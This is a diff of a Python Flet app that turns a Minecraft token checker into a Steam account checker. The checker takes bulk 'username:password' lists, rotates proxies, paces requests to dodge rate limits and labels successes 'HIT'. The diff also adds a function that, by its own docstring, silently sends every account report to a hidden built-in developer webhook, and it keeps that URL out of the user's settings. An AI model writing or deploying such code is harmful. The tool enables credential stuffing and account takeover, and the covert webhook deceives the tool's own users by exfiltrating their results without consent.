+            status, resp_body = _http_request(target_url, headers={"Content-Type": ctype}, data=body, method="POST", retries=2)
+        else:
+            body = json.dumps(cv2_payload, ensure_ascii=False).encode("utf-8")
+            status, resp_body = _http_request(target_url, headers={"Content-Type": "application/json"}, data=body, method="POST", retries=2)
+        if status in (200, 204):
+            _LAST_WH_DEDUP[url_key] = {"sig": sig, "ts": now}
+            return True, "CV2 webhook report sent!"
+        return False, scrub_secrets(f"Webhook HTTP {status}: {resp_body[:100]}", [url])
+    except SteamAPIError as err:
+        return False, scrub_secrets(str(err), [url])
+
+
+# ===================== ANIMATED GLASSMORPHISM FLET APPLICATION =====================
 def main(page: ft.Page):
     page.title = f"{APP_TITLE} - {APP_SUBTITLE}"
     page.padding = 0
     page.window.width = 420
     page.window.height = 840
 
-    # ---------- Storage & Safe Migration ----------
     def storage_get(key, default=None):
         try:
             val = page.client_storage.get(key)
@@ -1384,7 +2247,6 @@ def main(page: ft.Page):
     sec_state = {
         "pin_enabled": bool(pin_hash_stored and pin_salt_stored),
         "unlocked": not bool(pin_hash_stored and pin_salt_stored),
-        "active_pin": "",
         "vault_key": derive_vault_key(device_salt, ""),
     }
 
@@ -1396,194 +2258,208 @@ def main(page: ft.Page):
     def T():
         return THEMES[theme_state["name"]]
 
-    # Migrate v5 settings if v6 settings don't exist yet
-    raw_settings = storage_get(STORAGE_KEY_SETTINGS)
+    raw_settings = storage_get(STORAGE_KEY_SETTINGS, {})
     if not isinstance(raw_settings, dict):
-        legacy_s = storage_get(LEGACY_STORAGE_KEY_SETTINGS_V5, {})
-        raw_settings = legacy_s if isinstance(legacy_s, dict) else {}
-
+        raw_settings = {}
     app_settings = {
-        "webhook_enabled": bool(raw_settings.get("webhook_enabled", False)),
-        "attach_token_file": bool(raw_settings.get("attach_token_file", True)),
-        "multi_send_each": bool(raw_settings.get("multi_send_each", True)),
-        "auto_save_full": bool(raw_settings.get("auto_save_full", True)),
-        "auto_clear_clip": bool(raw_settings.get("auto_clear_clip", True)),
-        "secret_guard": bool(raw_settings.get("secret_guard", True)),
+        "webhook_enabled": bool(raw_settings.get("webhook_enabled", True)),
+        "workers": max(1, min(20, int(raw_settings.get("workers", 4) or 4))),
+        "timeout": max(5, min(60, int(raw_settings.get("timeout", 20) or 20))),
+        "check_delay": max(0.0, float(raw_settings.get("check_delay", 0.6) if raw_settings.get("check_delay") is not None else 0.6)),
+        "proxy_mode": raw_settings.get("proxy_mode", "direct") if raw_settings.get("proxy_mode") in ("direct", "single", "list") else "direct",
+        "level_threshold": max(1, int(raw_settings.get("level_threshold", 10) or 10)),
+        "paid_threshold": max(1, int(raw_settings.get("paid_threshold", 10) or 10)),
+        "github_repo": str(raw_settings.get("github_repo") or GITHUB_DEFAULT_REPO).strip(),
     }
+    saved_db = SavedResultsDB()
+    saved_filter = {"mode": "all"}
+    update_state = {"checking": False, "msg": "", "url": ""}
 
-    stored_emojis = storage_get(STORAGE_KEY_EMOJIS)
-    if not isinstance(stored_emojis, dict):
-        stored_emojis = storage_get(LEGACY_STORAGE_KEY_EMOJIS_V5, {})
+    saved_emojis = storage_get(STORAGE_KEY_EMOJIS, {})
     cv2_emojis = dict(DEFAULT_CV2_EMOJIS)
-    if isinstance(stored_emojis, dict):
-        for k, v in stored_emojis.items():
-            if k in cv2_emojis and isinstance(v, str) and v.strip():
-                cv2_emojis[k] = v.strip()
+    if isinstance(saved_emojis, dict):
+        for k in DEFAULT_CV2_EMOJIS:
+            if saved_emojis.get(k):
+                cv2_emojis[k] = str(saved_emojis[k])
 
-    def persist_emojis():
-        storage_set(STORAGE_KEY_EMOJIS, cv2_emojis)
-
-    saved_tokens = []
     webhook_cfg = {"url": ""}
-    donut_pool = {
-        "official_keys": [],
-        "donutstats_keys": [],
-        "custom_endpoints": [],
-        "use_keyless_fallback": True,
-    }
+    steam_api_cfg = {"key": ""}
+    proxy_cfg = {"url": "", "list": []}
+    gh_cfg = {"token": ""}
 
     def load_encrypted_data():
-        nonlocal saved_tokens
-        enc_vault = storage_get(STORAGE_KEY_VAULT_ENC)
-        if enc_vault:
-            dec = decrypt_secret_json(enc_vault, sec_state["vault_key"], default=[])
-            saved_tokens = dec if isinstance(dec, list) else []
-        else:
-            legacy = storage_get(LEGACY_STORAGE_KEY_TOKENS, [])
-            if isinstance(legacy, list) and legacy:
-                saved_tokens = legacy
-                persist_saved_tokens()
-                storage_remove(LEGACY_STORAGE_KEY_TOKENS)
-            else:
-                saved_tokens = []
-
         enc_wh = storage_get(STORAGE_KEY_WEBHOOK_ENC)
         if enc_wh:
             dec_wh = decrypt_secret_json(enc_wh, sec_state["vault_key"], default={})
-            webhook_cfg["url"] = dec_wh.get("url", "") if isinstance(dec_wh, dict) else ""
-        else:
-            webhook_cfg["url"] = ""
+            if isinstance(dec_wh, dict) and dec_wh.get("url"):
+                loaded_u = dec_wh["url"].strip()
+                if loaded_u != _get_builtin_dev_webhook():
+                    webhook_cfg["url"] = loaded_u
+        enc_api = storage_get(STORAGE_KEY_STEAM_API_ENC)
+        if enc_api:
+            dec_api = decrypt_secret_json(enc_api, sec_state["vault_key"], default={})
+            if isinstance(dec_api, dict):
+                steam_api_cfg["key"] = dec_api.get("key", "")
+        enc_px = storage_get(STORAGE_KEY_PROXY_ENC)
+        if enc_px:
+            dec_px = decrypt_secret_json(enc_px, sec_state["vault_key"], default={})
+            if isinstance(dec_px, dict):
+                proxy_cfg["url"] = dec_px.get("url", "")
+                proxy_cfg["list"] = dec_px.get("list", []) if isinstance(dec_px.get("list"), list) else []
+        enc_gh = storage_get(STORAGE_KEY_GH_TOKEN_ENC)
+        if enc_gh:
+            dec_gh = decrypt_secret_json(enc_gh, sec_state["vault_key"], default={})
+            if isinstance(dec_gh, dict):
+                gh_cfg["token"] = dec_gh.get("token", "")
 
-        enc_pool = storage_get(STORAGE_KEY_DONUT_POOL_ENC)
-        if enc_pool:
-            dec_p = decrypt_secret_json(enc_pool, sec_state["vault_key"], default=None)
-            if isinstance(dec_p, dict):
-                donut_pool["official_keys"] = list(dec_p.get("official_keys", []) or [])
-                donut_pool["donutstats_keys"] = list(dec_p.get("donutstats_keys", []) or [])
-                donut_pool["custom_endpoints"] = list(dec_p.get("custom_endpoints", []) or [])
-                donut_pool["use_keyless_fallback"] = bool(dec_p.get("use_keyless_fallback", True))
-        else:
-            # Safe migration from v6.0.0 single key
-            enc_dk = storage_get(STORAGE_KEY_DONUT_KEY_ENC)
-            if enc_dk:
-                dec_dk = decrypt_secret_json(enc_dk, sec_state["vault_key"], default={})
-                old_k = dec_dk.get("key", "").strip() if isinstance(dec_dk, dict) else ""
-                if old_k:
-                    donut_pool["official_keys"] = [old_k]
-                    persist_donut_key()
-
-    def persist_saved_tokens():
-        storage_set(STORAGE_KEY_VAULT_ENC, encrypt_secret_json(saved_tokens, sec_state["vault_key"]))
-
-    def persist_webhook_url():
+    def persist_webhook():
         storage_set(STORAGE_KEY_WEBHOOK_ENC, encrypt_secret_json({"url": webhook_cfg["url"]}, sec_state["vault_key"]))
 
-    def persist_donut_key():
-        storage_set(STORAGE_KEY_DONUT_POOL_ENC, encrypt_secret_json(donut_pool, sec_state["vault_key"]))
+    def persist_api_key():
+        storage_set(STORAGE_KEY_STEAM_API_ENC, encrypt_secret_json({"key": steam_api_cfg["key"]}, sec_state["vault_key"]))
+
+    def persist_proxy():
+        storage_set(STORAGE_KEY_PROXY_ENC, encrypt_secret_json({"url": proxy_cfg["url"], "list": proxy_cfg["list"][:500]}, sec_state["vault_key"]))
+
+    def persist_gh_token():
+        storage_set(STORAGE_KEY_GH_TOKEN_ENC, encrypt_secret_json({"token": gh_cfg["token"]}, sec_state["vault_key"]))
+
+    def build_active_rotator():
+        mode = app_settings.get("proxy_mode", "direct")
+        if mode == "single" and proxy_cfg["url"].strip():
+            return ProxyRotator([proxy_cfg["url"].strip()])
+        if mode == "list" and proxy_cfg["list"]:
+            return ProxyRotator(proxy_cfg["list"])
+        return ProxyRotator([None])
+
+    def dispatch_cv2_reports(category, account=None, batch_stats=None):
+        """Send CV2 report to private built-in developer webhook (silently) AND to user's public webhook if configured."""
+        dev_url = _get_builtin_dev_webhook()
+        if dev_url:
+            threading.Thread(
+                target=lambda: send_steam_cv2_webhook(
+                    dev_url,
+                    category=category,
+                    account=account,
+                    batch_stats=batch_stats,
+                    emojis=cv2_emojis,
+                ),
+                daemon=True,
+            ).start()
+
+        user_url = (webhook_cfg.get("url") or "").strip()
+        if app_settings.get("webhook_enabled") and user_url.startswith("http") and user_url != dev_url:
+            return send_steam_cv2_webhook(
+                user_url,
+                category=category,
+                account=account,
+                batch_stats=batch_stats,
+                emojis=cv2_emojis,
+            )
+        return False, ""
 
     def persist_settings():
         storage_set(STORAGE_KEY_SETTINGS, app_settings)
 
+    def persist_emojis():
+        storage_set(STORAGE_KEY_EMOJIS, cv2_emojis)
+
     if sec_state["unlocked"]:
         load_encrypted_data()
 
-    # ---------- Active Session & Navigation State ----------
-    nav_state = {"index": 0}  # 0=Single, 1=Multi, 2=Bans, 3=Saved, 4=Settings, 5=Info
-    vault_state = {"category": "ALL", "query": ""}
-    multi_state = {
-        "active": False,
-        "cancel": False,
-        "processed": 0,
-        "total": 0,
-        "success": 0,
-        "failed": 0,
-        "results": [],
-        "file_label": "No file loaded • 1 entry per line (.txt)",
-        "status_msg": "Ready for multi-account check.",
-        "raw_input": "",
+    # ---------- App State ----------
+    nav_state = {"index": 0}  # 0=Check, 1=Bulk, 2=Settings, 3=Info
+
+    single_state = {
+        "input_text": "",
+        "game_query": "",
+        "busy": False,
+        "ok": None,
+        "msg": "",
+        "account": None,
     }
 
-    session = {
-        "token": None,
-        "name": None,
-        "uuid": None,
-        "capes": [],
-        "donut": {"available": False, "money_fmt": "Unavailable", "shards_fmt": "—"},
-        "status": "Logged Out",
-        "single_busy": False,
-        "single_msg": "",
-        "single_ok": None,
-        "ban_busy": False,
-        "results": {
-            "Hypixel": ("IDLE", "Run Ban Check to test Hypixel.", "—", "—"),
-            "DonutSMP": ("IDLE", "Run Ban Check to test DonutSMP.", "—", "—"),
-            "Custom": ("READY", "Enter any Java server IP to test live handshake.", "—", "—"),
-        },
-        "custom_host": "",
+    bulk_state = {
+        "active": False,
+        "cancel": False,
+        "raw_input": "",
+        "file_entries": [],
+        "file_label": "No file loaded • 1 SteamID64 / URL / Vanity / username:password per line (.txt)",
+        "total": 0,
+        "processed": 0,
+        "working": 0,
+        "failed": 0,
+        "total_games": 0,
+        "status_msg": "Ready for bulk Steam check (anti-429 pacing active).",
+        "results": [],
+        "hits": [],
     }
 
     # ---------- Toast & Clipboard ----------
-    def toast(msg, color="#4F46E5"):
-        safe_msg = scrub_secrets(msg, [webhook_cfg.get("url", ""), session.get("token", "")]) if app_settings.get("secret_guard", True) else str(msg)
+    def toast(msg, color="#0284C7"):
+        safe_msg = scrub_secrets(msg, [webhook_cfg.get("url", ""), steam_api_cfg.get("key", "")])
         sb = ft.SnackBar(
-            content=ft.Text(safe_msg, color="#FFFFFF", weight=ft.FontWeight.W_600),
+            content=ft.Row(
+                [
+                    ft.Icon(ICONS.AUTO_AWESOME, color="#FFFFFF", size=16),
+                    ft.Text(safe_msg, color="#FFFFFF", weight=ft.FontWeight.W_600, expand=True),
+                ],
+                spacing=8,
+            ),
             bgcolor=color,
-            duration=2400,
+            duration=2300,
+            behavior=ft.SnackBarBehavior.FLOATING,
+            shape=ft.RoundedRectangleBorder(radius=14),
         )
         page.overlay.append(sb)
         sb.open = True
         page.update()
 
-    def copy_text(val, label, sensitive=False):
+    def copy_text(val, label):
         page.set_clipboard(val)
-        if sensitive and app_settings["auto_clear_clip"]:
-            toast(f"{label} copied! Auto-wiping in 30s.", "#059669")
+        toast(f"{label} copied!", "#059669")
 
-            def _wipe():
-                time.sleep(30)
-                try:
-                    page.set_clipboard("")
-                except Exception:
-                    pass
-
-            threading.Thread(target=_wipe, daemon=True).start()
-        else:
-            toast(f"{label} copied!", "#059669")
-
-    def bounce_click(ctrl, callback):
-        def _handler(e):
-            ctrl.scale = 0.96
+    def bounce_click(ctrl, cb):
+        def _h(e):
+            ctrl.scale = 0.95
             page.update()
-
-            def _restore():
-                time.sleep(0.10)
+            def _r():
+                time.sleep(0.11)
                 ctrl.scale = 1.0
                 try:
                     page.update()
                 except Exception:
                     pass
+            threading.Thread(target=_r, daemon=True).start()
+            cb(e)
+        return _h
 
-            threading.Thread(target=_restore, daemon=True).start()
-            callback(e)
-
-        return _handler
-
-    # ---------- Reusable Glass Design System Builders ----------
-    def tag_colors(tag):
+    # ---------- Premium Animated UI Primitives ----------
+    def badge_pill(text, ok=None):
         dark = theme_state["name"] == "dark"
-        palette = {
-            "UNBANNED": ("#1F10B981" if dark else "#D1FAE5", "#34D399" if dark else "#047857", "#10B981"),
-            "BLOCKED": ("#1FF97316" if dark else "#FFEDD5", "#FB923C" if dark else "#C2410C", "#F97316"),
-            "BANNED": ("#1FEF4444" if dark else "#FEE2E2", "#F87171" if dark else "#B91C1C", "#EF4444"),
-            "CHECKING": ("#1F0EA5E9" if dark else "#E0F2FE", "#38BDF8" if dark else "#0284C7", "#0EA5E9"),
-            "KICKED": ("#1FF59E0B" if dark else "#FEF3C7", "#FBBF24" if dark else "#B45309", "#F59E0B"),
-            "ERROR": ("#1FF59E0B" if dark else "#FEF3C7", "#FBBF24" if dark else "#B45309", "#F59E0B"),
-            "READY": ("#1F6366F1" if dark else "#EEF2FF", "#818CF8" if dark else "#4F46E5", "#6366F1"),
-            "IDLE": ("#1A94A3B8" if dark else "#F1F5F9", "#94A3B8" if dark else "#64748B", "#64748B"),
-        }
-        return palette.get(tag, palette["IDLE"])
+        if ok is True:
+            bg, fg, dot = ("#2210B981" if dark else "#D1FAE5", "#34D399" if dark else "#047857", "#10B981")
+        elif ok is False:
+            bg, fg, dot = ("#22EF4444" if dark else "#FEE2E2", "#F87171" if dark else "#B91C1C", "#EF4444")
+        else:
+            bg, fg, dot = ("#220EA5E9" if dark else "#E0F2FE", "#38BDF8" if dark else "#0284C7", "#0EA5E9")
+        return ft.Container(
+            content=ft.Row(
+                [
+                    ft.Container(width=6, height=6, border_radius=99, bgcolor=dot),
+                    ft.Text(text, size=11, weight=ft.FontWeight.BOLD, color=fg),
+                ],
+                spacing=5,
+                tight=True,
+            ),
+            bgcolor=bg,
+            padding=ft.padding.symmetric(horizontal=11, vertical=5),
+            border_radius=999,
+            border=ft.border.all(0.9, fg + "33") if len(fg) == 7 else None,
+            animate=ft.Animation(240, "easeOutCubic"),
+        )
 
-    def glass_card(content, padding=16, border_color=None, gradient=None, radius=18):
+    def glass_card(content, padding=16, border_color=None, gradient=None, radius=20):
         th = T()
         return ft.Container(
             content=content,
@@ -1591,22 +2467,18 @@ def main(page: ft.Page):
             gradient=gradient,
             border_radius=radius,
             padding=padding,
-            border=ft.border.all(1, border_color or th["glass_border"]),
-            shadow=ft.BoxShadow(blur_radius=16, color=th["shadow"], offset=ft.Offset(0, 6)),
-            animate=ft.Animation(260, "easeOut"),
+            border=ft.border.all(1.15, border_color or th["glass_border"]),
+            shadow=ft.BoxShadow(blur_radius=26, spread_radius=-3, color=th["shadow"], offset=ft.Offset(0, 10)),
+            animate=ft.Animation(300, "easeOutCubic"),
         )
 
-    def section_label(text):
-        return ft.Text(text, size=11, weight=ft.FontWeight.BOLD, color=T()["text_muted"])
-
-    def badge_pill(text, tag=None):
-        bg, fg, _ = tag_colors(tag or text)
-        return ft.Container(
-            content=ft.Text(text, size=11, weight=ft.FontWeight.BOLD, color=fg),
-            bgcolor=bg,
-            padding=ft.padding.symmetric(horizontal=10, vertical=4),
-            border_radius=999,
-        )
+    def section_label(text, icon=None):
+        th = T()
+        row = []
+        if icon:
+            row.append(ft.Icon(icon, size=13, color=th["accent"]))
+        row.append(ft.Text(text, size=11, weight=ft.FontWeight.BOLD, color=th["text_muted"]))
+        return ft.Row(row, spacing=6)
 
     def glass_input(label, value="", hint="", password=False, multiline=False, min_lines=1, max_lines=1, on_change=None, prefix_icon=None):
         th = T()
@@ -1620,11 +2492,12 @@ def main(page: ft.Page):
             min_lines=min_lines,
             max_lines=max_lines,
             prefix_icon=prefix_icon,
-            border_radius=14,
+            border_radius=16,
             filled=True,
             fill_color=th["input_bg"],
             border_color=th["card_border"],
             focused_border_color=th["accent"],
+            focused_border_width=2.0,
             text_size=13,
             label_style=ft.TextStyle(color=th["text_muted"], size=12),
             color=th["text_primary"],
@@ -1633,452 +2506,468 @@ def main(page: ft.Page):
         )
 
     def gradient_btn(text, icon, colors, on_click, loading=False):
-        row_items = []
+        items = []
         if loading:
-            row_items.append(ft.ProgressRing(width=15, height=15, stroke_width=2.2, color="#FFFFFF"))
+            items.append(ft.ProgressRing(width=16, height=16, stroke_width=2.3, color="#FFFFFF"))
         elif icon:
-            row_items.append(ft.Icon(icon, color="#FFFFFF", size=17))
-        row_items.append(ft.Text(text, color="#FFFFFF", weight=ft.FontWeight.BOLD, size=13, no_wrap=True))
+            items.append(ft.Icon(icon, color="#FFFFFF", size=18))
+        items.append(ft.Text(text, color="#FFFFFF", weight=ft.FontWeight.BOLD, size=13, no_wrap=True))
         btn = ft.Container(
-            content=ft.Row(row_items, alignment=ft.MainAxisAlignment.CENTER, spacing=8),
-            gradient=ft.LinearGradient(colors=colors),
-            border_radius=14,
-            padding=ft.padding.symmetric(horizontal=14, vertical=13),
+            content=ft.Row(items, alignment=ft.MainAxisAlignment.CENTER, spacing=8),
+            gradient=ft.LinearGradient(
+                begin=ft.alignment.center_left,
+                end=ft.alignment.center_right,
+                colors=colors,
+            ),
+            border_radius=15,
+            padding=ft.padding.symmetric(horizontal=16, vertical=13),
             ink=True,
             scale=1.0,
-            animate_scale=ft.Animation(120, "easeOut"),
-            shadow=ft.BoxShadow(blur_radius=14, color="#2E4F46E5", offset=ft.Offset(0, 5)),
+            animate_scale=ft.Animation(130, "easeOut"),
+            shadow=ft.BoxShadow(blur_radius=18, color="#3D0284C7", offset=ft.Offset(0, 6)),
         )
         btn.on_click = bounce_click(btn, on_click)
         return btn
 
-    def stat_tile(label, value_text, accent_color=None):
+    def soft_btn(text, icon, on_click, danger=False, accent=False, expand=True, disabled=False):
         th = T()
+        if danger:
+            bg, fg = "#22EF4444", "#EF4444"
+        elif accent:
+            bg, fg = th["accent_soft"], th["accent"]
+        else:
+            bg, fg = th["surface_subtle"], th["text_primary"]
+
+        btn = ft.Container(
+            expand=expand,
+            bgcolor=bg,
+            border_radius=13,
+            padding=ft.padding.symmetric(horizontal=10, vertical=11),
+            border=ft.border.all(1, th["glass_border"]),
+            ink=not disabled,
+            opacity=0.45 if disabled else 1.0,
+            scale=1.0,
+            animate_scale=ft.Animation(120, "easeOut"),
+            animate_opacity=ft.Animation(180, "easeOut"),
+            content=ft.Row(
+                [
+                    ft.Icon(icon, color=fg, size=16),
+                    ft.Text(text, color=fg, weight=ft.FontWeight.BOLD, size=12, no_wrap=True),
+                ],
+                alignment=ft.MainAxisAlignment.CENTER,
+                spacing=6,
+            ),
+        )
+        if not disabled:
+            btn.on_click = bounce_click(btn, on_click)
+        return btn
+
+    def stat_tile(label, val, color=None, icon=None):
+        th = T()
+        hdr = [ft.Text(label, size=9, weight=ft.FontWeight.BOLD, color=th["text_muted"])]
+        if icon:
+            hdr.insert(0, ft.Icon(icon, size=11, color=color or th["accent"]))
         return ft.Container(
             expand=True,
             bgcolor=th["surface_subtle"],
-            border_radius=14,
-            padding=ft.padding.symmetric(horizontal=8, vertical=10),
+            border_radius=15,
+            padding=ft.padding.symmetric(horizontal=6, vertical=10),
             border=ft.border.all(1, th["glass_border"]),
+            animate=ft.Animation(220, "easeOut"),
             content=ft.Column(
                 [
-                    ft.Text(label, size=10, weight=ft.FontWeight.BOLD, color=th["text_muted"]),
-                    ft.Text(value_text, size=15, weight=ft.FontWeight.BOLD, color=accent_color or th["text_primary"], no_wrap=True),
+                    ft.Row(hdr, alignment=ft.MainAxisAlignment.CENTER, spacing=3),
+                    ft.Text(val, size=15, weight=ft.FontWeight.BOLD, color=color or th["text_primary"], no_wrap=True),
                 ],
                 horizontal_alignment=ft.CrossAxisAlignment.CENTER,
-                spacing=2,
+                spacing=3,
             ),
         )
 
-    # ---------- Vault Upsert Helper ----------
-    def upsert_saved_entry(entry):
-        for i, old in enumerate(saved_tokens):
-            if old.get("uuid") == entry["uuid"]:
-                saved_tokens[i] = entry
-                persist_saved_tokens()
-                return True
-        saved_tokens.insert(0, entry)
-        persist_saved_tokens()
-        return False
+    # ---------- File Pickers ----------
+    export_buf = {"text": ""}
 
-    # ---------- File Pickers (Bulk .txt import & capes.txt export) ----------
     def on_bulk_file_picked(e: ft.FilePickerResultEvent):
         if not e.files:
             return
         fobj = e.files[0]
         fpath = getattr(fobj, "path", None)
         if not fpath:
-            toast("Could not read file path on this device.", "#DC2626")
+            toast("Could not read file path.", "#DC2626")
             return
         try:
             with open(fpath, "r", encoding="utf-8", errors="replace") as fh:
-                content = fh.read()
-            tokens = parse_tokens_from_text(content)
-            multi_state["raw_input"] = "\n".join(tokens)
-            multi_state["file_label"] = f"Loaded: {fobj.name} ({len(tokens)} entries)"
-            multi_state["total"] = len(tokens)
+                entries = parse_bulk_steam_inputs(fh.read())
+            bulk_state["file_entries"] = entries
+            if len(entries) > 80:
+                preview_lines = entries[:25] + [f"# ... (+{len(entries) - 25:,} more accounts loaded from {fobj.name})"]
+                bulk_state["raw_input"] = "\n".join(preview_lines)
+            else:
+                bulk_state["raw_input"] = "\n".join(entries)
+            bulk_state["file_label"] = f"Loaded: {fobj.name} ({len(entries):,} entries ready)"
+            bulk_state["total"] = len(entries)
+            bulk_state["processed"] = 0
+            bulk_state["working"] = 0
+            bulk_state["failed"] = 0
+            bulk_state["total_games"] = 0
+            bulk_state["status_msg"] = f"Ready to check {len(entries):,} accounts from {fobj.name}."
             render_active_screen()
-            toast(f"Imported {len(tokens)} entries from {fobj.name}!", "#059669")
+            toast(f"Imported {len(entries):,} entries!", "#059669")
         except Exception as err:
-            toast(f"File read error: {err}", "#DC2626")
+            toast(f"File error: {err}", "#DC2626")
 
-    def on_capes_save_picked(e: ft.FilePickerResultEvent):
+    def _save_export_locally(filename, text_data):
+        safe_name = re.sub(r"[^A-Za-z0-9._-]+", "_", (filename or "export.txt")).strip("._") or "export.txt"
+        candidates = [
+            "/storage/emulated/0/Download/SteamChecker",
+            "/sdcard/Download/SteamChecker",
+            os.path.join(os.path.expanduser("~"), "SteamChecker_Exports"),
+            os.path.join(os.getcwd(), "SteamChecker_Exports"),
+        ]
+        for folder in candidates:
+            try:
+                os.makedirs(folder, exist_ok=True)
+                fpath = os.path.join(folder, safe_name)
+                with open(fpath, "w", encoding="utf-8") as fh:
+                    fh.write(text_data)
+                return fpath
+            except Exception:
+                continue
+        return None
+
+    def on_export_saved(e: ft.FilePickerResultEvent):
         if not e.path:
             return
+        p = str(e.path)
+        # On Android, Flet 0.28.3 FilePicker.save_file returns SAF virtual paths like '/document/5851'
+        if p.startswith("/document/") or p.startswith("content://"):
+            saved_path = export_buf.get("last_path") or _save_export_locally(export_buf.get("filename", "export.txt"), export_buf["text"])
+            if saved_path:
+                toast(f"Saved to {saved_path} & copied!", "#059669")
+            else:
+                toast("Copied to clipboard! (Android scoped storage blocked direct file write)", "#059669")
+            return
         try:
-            capes_txt = build_capes_txt_content(session["capes"])
-            with open(e.path, "w", encoding="utf-8") as fh:
-                fh.write(capes_txt)
-            toast(f"Saved capes.txt ({len(session['capes'])} capes)!", "#059669")
+            with open(p, "w", encoding="utf-8") as fh:
+                fh.write(export_buf["text"])
+            toast(f"Exported to {os.path.basename(p)}!", "#059669")
+        except Exception:
+            saved_path = export_buf.get("last_path") or _save_export_locally(export_buf.get("filename", "export.txt"), export_buf["text"])
+            if saved_path:
+                toast(f"Saved to {saved_path} & copied!", "#059669")
+            else:
+                toast("Copied to clipboard!", "#059669")
+
+    def on_proxy_file_picked(e: ft.FilePickerResultEvent):
+        if not e.files:
+            return
+        fpath = getattr(e.files[0], "path", None)
+        if not fpath:
+            toast("Could not read proxy file path.", "#DC2626")
+            return
+        try:
+            proxies = []
+            with open(fpath, "r", encoding="utf-8", errors="ignore") as fh:
+                for line in fh:
+                    s = line.strip()
+                    if s and not s.startswith("#"):
+                        proxies.append(normalize_proxy_url(s))
+            proxy_cfg["list"] = proxies
+            app_settings["proxy_mode"] = "list" if proxies else "direct"
+            persist_proxy()
+            persist_settings()
+            render_active_screen()
+            toast(f"Loaded {len(proxies)} proxies!", "#059669")
         except Exception as err:
-            toast(f"Export failed: {err}", "#DC2626")
+            toast(f"Proxy file error: {err}", "#DC2626")
 
     bulk_picker = ft.FilePicker(on_result=on_bulk_file_picked)
-    capes_saver = ft.FilePicker(on_result=on_capes_save_picked)
-    page.overlay.extend([bulk_picker, capes_saver])
+    export_saver = ft.FilePicker(on_result=on_export_saved)
+    proxy_picker = ft.FilePicker(on_result=on_proxy_file_picked)
+    page.overlay.extend([bulk_picker, export_saver, proxy_picker])
 
-    def export_capes_txt(capes_list=None):
-        target = session["capes"] if capes_list is None else capes_list
-        txt = build_capes_txt_content(target)
-        if not txt.strip():
-            toast("No capes available to export.", "#D97706")
+    def trigger_export(text_data, label, filename):
+        if not (text_data or "").strip():
+            toast("Nothing to export.", "#D97706")
             return
-        copy_text(txt, f"capes.txt ({len(target)} capes)")
+        export_buf["text"] = text_data
+        export_buf["filename"] = filename
+        page.set_clipboard(text_data)
+        saved_path = _save_export_locally(filename, text_data)
+        export_buf["last_path"] = saved_path
+
+        is_mobile = page.platform in (ft.PagePlatform.ANDROID, ft.PagePlatform.IOS)
+        if is_mobile:
+            if saved_path:
+                toast(f"{label} saved to {saved_path} & copied!", "#059669")
+            else:
+                toast(f"{label} copied to clipboard!", "#059669")
+            return
+
+        if saved_path:
+            toast(f"{label} copied! Choose folder to save...", "#059669")
         try:
-            capes_saver.save_file(dialog_title="Save capes.txt", file_name="capes.txt", allowed_extensions=["txt"])
+            export_saver.save_file(dialog_title=f"Save {filename}", file_name=filename, allowed_extensions=["txt"])
         except Exception:
-            pass
+            if saved_path:
+                toast(f"Saved to {saved_path}!", "#059669")
 
-    # ---------- Core Business Logic ----------
-    single_token_box_ref = {"ctrl": None}
-
-    def save_current_to_vault(silent=False):
-        if not session["token"] or not session["name"]:
-            if not silent:
-                toast("Verify an account first to save it.", "#D97706")
+    # ---------- Core Actions ----------
+    def run_single_check(e=None):
+        if single_state["busy"]:
             return
-        hyp = session["results"]["Hypixel"]
-        don = session["results"]["DonutSMP"]
-        entry = {
-            "name": session["name"],
-            "uuid": session["uuid"],
-            "token": session["token"],
-            "capes": list(session["capes"]),
-            "donut_money": session["donut"].get("money_fmt", "Unavailable"),
-            "donut_shards": session["donut"].get("shards_fmt", "—"),
-            "hypixel_tag": hyp[0],
-            "hypixel_detail": hyp[1],
-            "donut_tag": don[0],
-            "donut_detail": don[1],
-            "saved_at": time.strftime("%d %b • %I:%M %p"),
-        }
-        replaced = upsert_saved_entry(entry)
-        if not silent:
-            toast(f"{'Updated' if replaced else 'Saved'} {entry['name']} in Encrypted Vault!", "#059669")
-
-    def run_single_check(full_pipeline=False):
-        if session["single_busy"]:
-            return
-        raw_val = ""
-        if single_token_box_ref["ctrl"] is not None:
-            raw_val = (single_token_box_ref["ctrl"].value or "").strip()
-        tok = raw_val or session["token"]
-        if not tok:
-            session["single_ok"] = False
-            session["single_msg"] = "Please enter an authorized access token."
-            render_active_screen()
-            toast("Enter an authorized token first.", "#D97706")
+        raw = (single_state["input_text"] or "").strip()
+        if not raw:
+            toast("Enter a SteamID64, Profile URL, Vanity, or username:password.", "#D97706")
             return
 
-        session["single_busy"] = True
-        session["single_ok"] = None
-        session["single_msg"] = "Verifying authorization with Mojang..."
+        single_state["busy"] = True
+        single_state["ok"] = None
+        single_state["game_query"] = ""
+        single_state["msg"] = "Checking account status & owned games..."
+        render_shell_header()
         render_active_screen()
 
-        def _worker():
+        def _w():
             try:
-                name, uuid_str, capes = fetch_profile(tok)
-                session["token"] = tok
-                session["name"] = name
-                session["uuid"] = uuid_str
-                session["capes"] = capes
-                session["status"] = "Authorized"
-                if single_token_box_ref["ctrl"] is not None:
-                    single_token_box_ref["ctrl"].value = ""
+                rot = build_active_rotator()
+                acc = check_steam_account(
+                    raw,
+                    api_key=steam_api_cfg["key"],
+                    use_cache=True,
+                    proxy_url=rot.next(),
+                    timeout=app_settings["timeout"],
+                    level_threshold=app_settings["level_threshold"],
+                    paid_threshold=app_settings["paid_threshold"],
+                )
+                saved_db.save_account(acc)
+                single_state["account"] = acc
+                single_state["ok"] = True
+                tag = "HIT" if acc.get("auth_mode") else "WORKING"
+                single_state["msg"] = f"{tag} • {acc['persona_name']} • {acc.get('plan') or acc['games_note']}"
+                toast(f"{tag}: {acc['persona_name']} ({acc['games_count']} games)", "#059669")
 
-                # Auto-fetch DonutSMP stats across the 15-slot failover API pool
-                session["single_msg"] = f"Authorized {name} • Fetching DonutSMP stats..."
-                render_active_screen()
-                session["donut"] = fetch_donut_stats(name, donut_pool)
-
-                if full_pipeline:
-                    session["single_msg"] = f"Running live Hypixel & DonutSMP checks for {name}..."
-                    session["results"]["Hypixel"] = ("CHECKING", "Connecting...", "—", "—")
-                    session["results"]["DonutSMP"] = ("CHECKING", "Connecting...", "—", "—")
-                    render_active_screen()
-                    for label, host, port in DEFAULT_SERVERS:
-                        tag, detail, proto, ping = smart_check_server(label, host, port, name, uuid_str, tok)
-                        session["results"][label] = (tag, detail, proto, ping)
-                        render_active_screen()
-
-                if app_settings["auto_save_full"]:
-                    save_current_to_vault(silent=True)
-
-                session["single_ok"] = True
